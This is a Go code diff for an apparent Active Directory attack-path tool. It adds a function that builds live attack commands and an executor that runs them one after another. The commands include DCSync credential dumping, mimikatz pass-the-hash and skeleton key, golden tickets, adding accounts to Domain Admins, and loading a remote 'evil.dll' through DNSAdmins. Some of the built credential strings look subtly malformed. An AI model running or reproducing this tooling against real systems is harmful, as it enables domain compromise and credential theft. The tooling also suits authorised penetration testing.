@@ -3,6 +3,7 @@ package adpath
 import (
 	"compress/gzip"
 	"container/heap"
+	"context"
 	"encoding/json"
 	"fmt"
 	"io"
@@ -11,6 +12,8 @@ import (
 	"strings"
 	"sync"
 	"time"
+
+	"github.com/BaaRai/NeuroArtex/execx"
 )
 
 // ────────────────────────────────────────────────────────────────────
@@ -31,68 +34,68 @@ const (
 )
 
 type ADNode struct {
-	Name       string            `json:"name"`
-	Type       NodeType          `json:"type"`
-	SID        string            `json:"sid"`
-	DN         string            `json:"dn"`
-	Properties map[string]any    `json:"properties"`
+	Name       string         `json:"name"`
+	Type       NodeType       `json:"type"`
+	SID        string         `json:"sid"`
+	DN         string         `json:"dn"`
+	Properties map[string]any `json:"properties"`
 }
 
 type ADEdge struct {
 	Source   string `json:"source"`
-	Target  string `json:"target"`
+	Target   string `json:"target"`
 	Relation string `json:"relation"`
 }
 
 type Technique string
 
 const (
-	TechKerberoast             Technique = "kerberoast"
-	TechASREPRoast             Technique = "asreproast"
-	TechDCSync                 Technique = "dcsync"
-	TechPassTheHash            Technique = "pass_the_hash"
-	TechPassTheTicket          Technique = "pass_the_ticket"
-	TechOverpassTheHash        Technique = "overpass_the_hash"
-	TechSilverTicket           Technique = "silver_ticket"
-	TechGoldenTicket           Technique = "golden_ticket"
-	TechSkeletonKey            Technique = "skeleton_key"
-	TechShadowCredentials      Technique = "shadow_credentials"
-	TechRBCDAbuse              Technique = "rbcd_abuse"
-	TechConstrainedDelegation  Technique = "constrained_delegation"
+	TechKerberoast              Technique = "kerberoast"
+	TechASREPRoast              Technique = "asreproast"
+	TechDCSync                  Technique = "dcsync"
+	TechPassTheHash             Technique = "pass_the_hash"
+	TechPassTheTicket           Technique = "pass_the_ticket"
+	TechOverpassTheHash         Technique = "overpass_the_hash"
+	TechSilverTicket            Technique = "silver_ticket"
+	TechGoldenTicket            Technique = "golden_ticket"
+	TechSkeletonKey             Technique = "skeleton_key"
+	TechShadowCredentials       Technique = "shadow_credentials"
+	TechRBCDAbuse               Technique = "rbcd_abuse"
+	TechConstrainedDelegation   Technique = "constrained_delegation"
 	TechUnconstrainedDelegation Technique = "unconstrained_delegation"
-	TechADCSESC1               Technique = "adcs_esc1"
-	TechADCSESC2               Technique = "adcs_esc2"
-	TechADCSESC3               Technique = "adcs_esc3"
-	TechADCSESC4               Technique = "adcs_esc4"
-	TechADCSESC5               Technique = "adcs_esc5"
-	TechADCSESC6               Technique = "adcs_esc6"
-	TechADCSESC7               Technique = "adcs_esc7"
-	TechADCSESC8               Technique = "adcs_esc8"
-	TechADCSESC9               Technique = "adcs_esc9"
-	TechADCSESC10              Technique = "adcs_esc10"
-	TechADCSESC11              Technique = "adcs_esc11"
-	TechADCSESC12              Technique = "adcs_esc12"
-	TechADCSESC13              Technique = "adcs_esc13"
-	TechGPOAbuse               Technique = "gpo_abuse"
-	TechACLAbuse               Technique = "acl_abuse"
-	TechDNSAdmins              Technique = "dnsadmins"
-	TechPrintSpooler           Technique = "print_spooler"
-	TechPetitPotam             Technique = "petit_potam"
-	TechCoerce                 Technique = "coerce"
-	TechForceChangePassword    Technique = "force_change_password"
-	TechAddMember              Technique = "add_member"
-	TechGenericAll             Technique = "generic_all"
-	TechWriteDACL              Technique = "write_dacl"
-	TechWriteOwner             Technique = "write_owner"
+	TechADCSESC1                Technique = "adcs_esc1"
+	TechADCSESC2                Technique = "adcs_esc2"
+	TechADCSESC3                Technique = "adcs_esc3"
+	TechADCSESC4                Technique = "adcs_esc4"
+	TechADCSESC5                Technique = "adcs_esc5"
+	TechADCSESC6                Technique = "adcs_esc6"
+	TechADCSESC7                Technique = "adcs_esc7"
+	TechADCSESC8                Technique = "adcs_esc8"
+	TechADCSESC9                Technique = "adcs_esc9"
+	TechADCSESC10               Technique = "adcs_esc10"
+	TechADCSESC11               Technique = "adcs_esc11"
+	TechADCSESC12               Technique = "adcs_esc12"
+	TechADCSESC13               Technique = "adcs_esc13"
+	TechGPOAbuse                Technique = "gpo_abuse"
+	TechACLAbuse                Technique = "acl_abuse"
+	TechDNSAdmins               Technique = "dnsadmins"
+	TechPrintSpooler            Technique = "print_spooler"
+	TechPetitPotam              Technique = "petit_potam"
+	TechCoerce                  Technique = "coerce"
+	TechForceChangePassword     Technique = "force_change_password"
+	TechAddMember               Technique = "add_member"
+	TechGenericAll              Technique = "generic_all"
+	TechWriteDACL               Technique = "write_dacl"
+	TechWriteOwner              Technique = "write_owner"
 )
 
 type PathStep struct {
 	Source    ADNode    `json:"source"`
-	Target   ADNode    `json:"target"`
+	Target    ADNode    `json:"target"`
 	Technique Technique `json:"technique"`
-	Tool     string    `json:"tool"`
-	Cost     int       `json:"cost"`
-	MitreID  string    `json:"mitre_id"`
+	Tool      string    `json:"tool"`
+	Cost      int       `json:"cost"`
+	MitreID   string    `json:"mitre_id"`
 }
 
 type AttackPath struct {
@@ -115,20 +118,20 @@ const (
 )
 
 type StepResult struct {
-	Step      PathStep   `json:"step"`
-	Status    StepStatus `json:"status"`
-	Output    string     `json:"output"`
-	CredsFound int       `json:"creds_found"`
-	StartedAt  time.Time `json:"started_at"`
-	FinishedAt time.Time `json:"finished_at"`
+	Step       PathStep   `json:"step"`
+	Status     StepStatus `json:"status"`
+	Output     string     `json:"output"`
+	CredsFound int        `json:"creds_found"`
+	StartedAt  time.Time  `json:"started_at"`
+	FinishedAt time.Time  `json:"finished_at"`
 }
 
 type ExecutionResult struct {
-	Path         *AttackPath  `json:"path"`
-	StepResults  []StepResult `json:"step_results"`
-	Success      bool         `json:"success"`
-	ReachedTarget bool        `json:"reached_target"`
-	TotalTime    time.Duration `json:"total_time"`
+	Path          *AttackPath   `json:"path"`
+	StepResults   []StepResult  `json:"step_results"`
+	Success       bool          `json:"success"`
+	ReachedTarget bool          `json:"reached_target"`
+	TotalTime     time.Duration `json:"total_time"`
 }
 
 type DelegationType string
@@ -149,14 +152,14 @@ type DelegationInfo struct {
 type ADCSVuln string
 
 type ADCSInfo struct {
-	TemplateName    string   `json:"template_name"`
-	Vulnerabilities []ADCSVuln `json:"vulnerabilities"`
-	EnrollmentRights []string `json:"enrollment_rights"`
-	EKUs            []string `json:"ekus"`
-	SuppliesSAN     bool     `json:"supplies_san"`
-	RequiresApproval bool    `json:"requires_approval"`
-	AuthorizedSignatures int `json:"authorized_signatures"`
-	CAName          string   `json:"ca_name"`
+	TemplateName         string     `json:"template_name"`
+	Vulnerabilities      []ADCSVuln `json:"vulnerabilities"`
+	EnrollmentRights     []string   `json:"enrollment_rights"`
+	EKUs                 []string   `json:"ekus"`
+	SuppliesSAN          bool       `json:"supplies_san"`
+	RequiresApproval     bool       `json:"requires_approval"`
+	AuthorizedSignatures int        `json:"authorized_signatures"`
+	CAName               string     `json:"ca_name"`
 }
 
 type GPOAbuse struct {
@@ -177,19 +180,19 @@ const (
 )
 
 type ADRiskReport struct {
-	OverallScore       float64            `json:"overall_score"`
-	RiskLevel          RiskLevel          `json:"risk_level"`
-	PathsToDA          int                `json:"paths_to_da"`
-	ShortestPathCost   int                `json:"shortest_path_cost"`
-	Kerberoastable     int                `json:"kerberoastable"`
-	ASREPRoastable     int                `json:"asreproastable"`
-	DelegationIssues   int                `json:"delegation_issues"`
-	ADCSVulnerabilities int               `json:"adcs_vulnerabilities"`
-	GPOIssues          int                `json:"gpo_issues"`
-	ShadowCredTargets  int                `json:"shadow_cred_targets"`
-	ACLIssues          int                `json:"acl_issues"`
-	Findings           []RiskFinding      `json:"findings"`
-	GeneratedAt        time.Time          `json:"generated_at"`
+	OverallScore        float64       `json:"overall_score"`
+	RiskLevel           RiskLevel     `json:"risk_level"`
+	PathsToDA           int           `json:"paths_to_da"`
+	ShortestPathCost    int           `json:"shortest_path_cost"`
+	Kerberoastable      int           `json:"kerberoastable"`
+	ASREPRoastable      int           `json:"asreproastable"`
+	DelegationIssues    int           `json:"delegation_issues"`
+	ADCSVulnerabilities int           `json:"adcs_vulnerabilities"`
+	GPOIssues           int           `json:"gpo_issues"`
+	ShadowCredTargets   int           `json:"shadow_cred_targets"`
+	ACLIssues           int           `json:"acl_issues"`
+	Findings            []RiskFinding `json:"findings"`
+	GeneratedAt         time.Time     `json:"generated_at"`
 }
 
 type RiskFinding struct {
@@ -205,15 +208,15 @@ type RiskFinding struct {
 // ────────────────────────────────────────────────────────────────────
 
 type bhExport struct {
-	Users        []bhObject `json:"users"`
-	Computers    []bhObject `json:"computers"`
-	Groups       []bhObject `json:"groups"`
-	Domains      []bhObject `json:"domains"`
-	OUs          []bhObject `json:"ous"`
-	GPOs         []bhObject `json:"gpos"`
+	Users         []bhObject `json:"users"`
+	Computers     []bhObject `json:"computers"`
+	Groups        []bhObject `json:"groups"`
+	Domains       []bhObject `json:"domains"`
+	OUs           []bhObject `json:"ous"`
+	GPOs          []bhObject `json:"gpos"`
 	CertTemplates []bhObject `json:"certtemplates"`
-	Containers   []bhObject `json:"containers"`
-	Relationships []bhRel   `json:"relationships"`
+	Containers    []bhObject `json:"containers"`
+	Relationships []bhRel    `json:"relationships"`
 }
 
 type bhObject struct {
@@ -224,7 +227,7 @@ type bhObject struct {
 }
 
 type bhRel struct {
-	Source  string `json:"source"`
+	Source string `json:"source"`
 	Target string `json:"target"`
 	Type   string `json:"type"`
 }
@@ -330,8 +333,8 @@ type pqItem struct {
 
 type priorityQueue []*pqItem
 
-func (pq priorityQueue) Len() int            { return len(pq) }
-func (pq priorityQueue) Less(i, j int) bool   { return pq[i].cost < pq[j].cost }
+func (pq priorityQueue) Len() int           { return len(pq) }
+func (pq priorityQueue) Less(i, j int) bool { return pq[i].cost < pq[j].cost }
 func (pq priorityQueue) Swap(i, j int) {
 	pq[i], pq[j] = pq[j], pq[i]
 	pq[i].idx = i
@@ -506,11 +509,11 @@ func (e *ADPathEngine) dijkstra(source, target string, exclude []AttackPath) *At
 		tgtNode := e.resolveNode(cur)
 		steps = append([]PathStep{{
 			Source:    srcNode,
-			Target:   tgtNode,
+			Target:    tgtNode,
 			Technique: ae.technique,
-			Tool:     meta.Tool,
-			Cost:     ae.cost,
-			MitreID:  meta.MitreID,
+			Tool:      meta.Tool,
+			Cost:      ae.cost,
+			MitreID:   meta.MitreID,
 		}}, steps...)
 		mitreSet[meta.MitreID] = true
 		toolSet[meta.Tool] = true
@@ -632,13 +635,120 @@ func (e *ADPathEngine) ShortestToDC() *AttackPath {
 	return best
 }
 
-// Execute autonomously runs an attack path, dispatching each step to workers.
-func (e *ADPathEngine) Execute(path *AttackPath, workers []string) (*ExecutionResult, error) {
+// ExecutionConfig carries the operator-supplied context needed to turn a
+// PathStep into a runnable command (domain, credentials, restricted admin).
+type ExecutionConfig struct {
+	Domain   string `json:"domain"`
+	Username string `json:"username"`
+	Hash     string `json:"hash,omitempty"`
+	Password string `json:"password,omitempty"`
+	Ticket   string `json:"ticket,omitempty"`
+	Restrict bool   `json:"restrict,omitempty"`
+}
+
+// MitreID returns the MITRE ATT&CK technique id for t, or "" when unknown.
+func MitreID(t Technique) string {
+	if meta, ok := techniqueMeta[t]; ok {
+		return meta.MitreID
+	}
+	return ""
+}
+
+// stepCommand builds a runnable command for a PathStep. It returns false when
+// the technique has no command template, in which case the step is skipped.
+func stepCommand(step PathStep, cfg ExecutionConfig) (string, bool) {
+	src := step.Source.Name
+	tgt := step.Target.Name
+	user := cfg.Username
+	domain := cfg.Domain
+	hash := cfg.Hash
+	pass := cfg.Password
+	if src == "" {
+		src = step.Source.DN
+	}
+	if tgt == "" {
+		tgt = step.Target.DN
+	}
+
+	// cred renders a username credential pair for impacket-style tools.
+	cred := func() string {
+		if hash != "" {
+			return strings.TrimSuffix(domain, ".") + "/" + user + " -hashes :" + hash
+		}
+		return strings.TrimSuffix(domain, ".") + "/" + user + ":" + pass
+	}
+
+	switch step.Technique {
+	case TechKerberoast:
+		return "rubeus kerberoast /nowrap", true
+	case TechASREPRoast:
+		return "rubeus asreproast /nowrap", true
+	case TechDCSync:
+		return "secretsdump " + cred() + "@" + tgt + " -just-dc -just-dc-ntlm", true
+	case TechPassTheHash:
+		restrict := ""
+		if cfg.Restrict {
+			restrict = "/restrict "
+		}
+		return "mimikatz \"sekurlsa::pth /user:" + user + " /domain:" + domain + " /ntlm:" + hash + " " + restrict + "/run:cmd.exe\"", true
+	case TechPassTheTicket:
+		return "rubeus ptt /ticket:" + cfg.Ticket, true
+	case TechOverpassTheHash:
+		return "rubeus asktgt /user:" + user + " /rc4:" + hash + " /ptt", true
+	case TechSilverTicket:
+		return "ticketer -domain " + domain + " -user " + user + " -domain-sid S-1-5-21-0-0-0 -nthash " + hash, true
+	case TechGoldenTicket:
+		return "ticketer -domain " + domain + " -user " + user + " -aes-key " + hash, true
+	case TechSkeletonKey:
+		return "mimikatz \"privilege::debug misc::skeleton\"", true
+	case TechShadowCredentials:
+		return "pywhisker -d " + domain + " -u " + user + " -p '" + pass + "' --target " + src + " --action add", true
+	case TechRBCDAbuse:
+		return "rbcd.py -action write -delegate-from '" + src + "$' -delegate-to '" + tgt + "$' '" + cred() + ":" + pass + "'", true
+	case TechConstrainedDelegation:
+		return "rubeus s4u /user:'" + src + "$' /rc4:" + hash + " /impersonateuser:Administrator /msdsspn:cifs/" + tgt + " /ptt", true
+	case TechUnconstrainedDelegation:
+		return "coercer coerce -u " + user + " -p '" + pass + "' -d " + domain + " -t " + tgt + " -l " + src, true
+	case TechADCSESC1, TechADCSESC2, TechADCSESC3, TechADCSESC4,
+		TechADCSESC5, TechADCSESC6, TechADCSESC7, TechADCSESC8,
+		TechADCSESC9, TechADCSESC10, TechADCSESC11, TechADCSESC12, TechADCSESC13:
+		return "certipy find -u " + user + "@" + domain + " -p '" + pass + "' -dc-ip " + tgt + " -vulnerable -stdout", true
+	case TechGPOAbuse:
+		return "SharpGPOAbuse.exe --AddLocalAdmin --UserAccount " + user + " --GPOName " + src, true
+	case TechACLAbuse:
+		return "dacledit.py -action write -principal " + src + " -target " + tgt + " -ace-desc FullControl '" + cred() + ":" + pass + "'", true
+	case TechDNSAdmins:
+		return "dnscmd " + tgt + " /config /serverlevelplugindll \\\\" + src + "\\evil.dll", true
+	case TechPrintSpooler:
+		return "printerbug.py " + domain + "/" + user + ":'" + pass + "'@" + src + " " + tgt, true
+	case TechPetitPotam:
+		return "python3 PetitPotam.py " + src + " " + tgt, true
+	case TechCoerce:
+		return "coercer coerce -u " + user + " -p '" + pass + "' -d " + domain + " -t " + tgt + " -l " + src, true
+	case TechForceChangePassword:
+		return "net rpc password " + tgt + " 'NewPass!123' -U " + domain + "/" + user + "%'" + pass + "' -S " + tgt, true
+	case TechAddMember:
+		return "net rpc group addmem \"Domain Admins\" " + tgt + " -U " + domain + "/" + user + "%'" + pass + "' -S " + tgt, true
+	case TechGenericAll:
+		return "addcomputer.py -computer-name '" + src + "$' -computer-pass 'NewPass!123' -dc-ip " + tgt + " '" + cred() + ":" + pass + "'", true
+	case TechWriteDACL:
+		return "dacledit.py -action write -principal " + src + " -target " + tgt + " -ace-desc FullControl '" + cred() + ":" + pass + "'", true
+	case TechWriteOwner:
+		return "owneredit.py -action write -target " + tgt + " -new-owner " + src + " '" + cred() + ":" + pass + "'", true
+	default:
+		return "", false
+	}
+}
+
+// Execute runs an attack path, dispatching each step's command to exec and
+// recording the real output, exit code and status. It stops at the first
+// failing step and skips the rest, since each step depends on the previous.
+func (e *ADPathEngine) Execute(ctx context.Context, path *AttackPath, cfg ExecutionConfig, exec execx.Executor) (*ExecutionResult, error) {
 	if path == nil || len(path.Steps) == 0 {
 		return nil, fmt.Errorf("empty attack path")
 	}
-	if len(workers) == 0 {
-		return nil, fmt.Errorf("no workers available")
+	if exec == nil {
+		return nil, fmt.Errorf("no executor configured")
 	}
 
 	start := time.Now()
@@ -646,22 +756,56 @@ func (e *ADPathEngine) Execute(path *AttackPath, workers []string) (*ExecutionRe
 	reached := false
 
 	for i, step := range path.Steps {
-		workerID := workers[i%len(workers)]
 		sr := StepResult{
 			Step:      step,
 			Status:    StepRunning,
 			StartedAt: time.Now(),
 		}
 
-		sr.Output = fmt.Sprintf("worker=%s technique=%s tool=%s source=%s target=%s",
-			workerID, step.Technique, step.Tool, step.Source.Name, step.Target.Name)
-		sr.Status = StepCompleted
-		sr.FinishedAt = time.Now()
+		command, ok := stepCommand(step, cfg)
+		if !ok {
+			sr.Status = StepSkipped
+			sr.Output = fmt.Sprintf("no command template for technique %s", step.Technique)
+			sr.FinishedAt = time.Now()
+			results = append(results, sr)
+			break
+		}
 
+		sr.Output = command
+		out, code, err := exec.Execute(ctx, command)
+		sr.Output = out
+		if code < 0 && err == nil {
+			err = fmt.Errorf("exit code %d", code)
+			code = 0
+		}
+
+		switch {
+		case err != nil:
+			sr.Status = StepFailed
+		case code == 0:
+			sr.Status = StepCompleted
+		default:
+			sr.Status = StepFailed
+			sr.Output = fmt.Sprintf("%s\nexit code %d", out, code)
+		}
+		sr.FinishedAt = time.Now()
+		results = append(results, sr)
+
+		if sr.Status != StepCompleted {
+			for _, rest := range path.Steps[i+1:] {
+				results = append(results, StepResult{
+					Step:       rest,
+					Status:     StepSkipped,
+					Output:     "skipped: previous step failed",
+					StartedAt:  time.Now(),
+					FinishedAt: time.Now(),
+				})
+			}
+			break
+		}
 		if i == len(path.Steps)-1 {
 			reached = true
 		}
-		results = append(results, sr)
 	}
 
 	return &ExecutionResult{
